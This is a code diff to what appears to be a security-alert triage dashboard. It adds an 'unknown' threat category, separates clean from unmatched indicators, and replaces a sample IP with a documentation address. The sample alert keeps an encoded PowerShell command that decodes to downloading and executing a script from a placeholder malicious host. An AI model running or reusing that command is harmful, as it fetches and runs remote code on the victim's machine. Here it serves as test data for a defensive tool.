@@ -89,6 +89,9 @@ st.markdown("""
     .threat-clean {
         color: #4CAF50;
     }
+    .threat-unknown {
+        color: #9E9E9E;
+    }
 </style>
 """, unsafe_allow_html=True)
 
@@ -155,7 +158,7 @@ def save_investigation(alert_text: str, results: Dict[str, Any]):
         'alert_type': results.get('parsed_alert', {}).get('alert_type', 'unknown'),
         'ioc_count': sum(len(v) for v in results.get('iocs', {}).values()),
         'mitre_techniques': [t['technique_id'] for t in results.get('mitre_techniques', [])[:3]],
-        'playbook_used': results.get('playbook', {}).get('name', 'None'),
+        'playbook_used': (results.get('playbook') or {}).get('name', 'None'),
         'threat_summary': results.get('threat_intel', {}).get('summary', {})
     }
     
@@ -452,7 +455,7 @@ def render_results(results: Dict[str, Any]):
         summary = threat_intel.get('summary', {})
         
         # Summary metrics
-        col1, col2, col3, col4 = st.columns(4)
+        col1, col2, col3, col4, col5 = st.columns(5)
         with col1:
             st.metric("Total Analyzed", summary.get('total_iocs', 0))
         with col2:
@@ -460,7 +463,16 @@ def render_results(results: Dict[str, Any]):
         with col3:
             st.metric("Suspicious", summary.get('known_suspicious', 0))
         with col4:
-            st.metric("Unknown/Clean", summary.get('unknown', 0))
+            st.metric("Known Clean", summary.get('known_clean', 0))
+        with col5:
+            st.metric("No Intel Match", summary.get('unknown', 0))
+
+        checked = threat_intel.get('sources_checked', {})
+        st.caption(
+            f"Checked against {checked.get('curated_entries', 0)} curated entries and "
+            f"{checked.get('feed_entries', 0)} feed entries from {checked.get('feed_files', 0)} local feed file(s). "
+            "'Unknown' means no match, not clean."
+        )
         
         if enrichments:
             st.markdown("#### Enrichment Details")
@@ -474,15 +486,19 @@ def render_results(results: Dict[str, Any]):
                 elif reputation == 'suspicious':
                     icon = "🟠"
                     color_class = "threat-suspicious"
-                else:
+                elif reputation == 'clean':
                     icon = "🟢"
                     color_class = "threat-clean"
+                else:
+                    icon = "⚪"
+                    color_class = "threat-unknown"
                 
                 with st.expander(f"{icon} {ioc_value} - {reputation.upper()}"):
                     st.markdown(f"**Reputation:** <span class='{color_class}'>{reputation}</span>", unsafe_allow_html=True)
                     if intel.get('threat_score') is not None:
                         st.markdown(f"**Threat Score:** {intel['threat_score']}/100")
                     st.markdown(f"**Context:** {intel.get('threat_context', 'N/A')}")
+                    st.markdown(f"**Source:** {intel.get('source') or 'none'}")
                     if intel.get('threat_types'):
                         st.markdown(f"**Threat Types:** {', '.join(intel['threat_types'])}")
         else:
@@ -550,7 +566,7 @@ Host: WORKSTATION-001
 User: john.doe
 Process: powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AbQBhAGwAdwBhAHIAZQAuAGUAdgBpAGwALgBjAG8AbQAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA
 Parent Process: explorer.exe
-Destination IP: 45.33.32.156
+Destination IP: 203.0.113.66
 Time: 2025-03-09 10:30:45 UTC
 Severity: High"""
     )
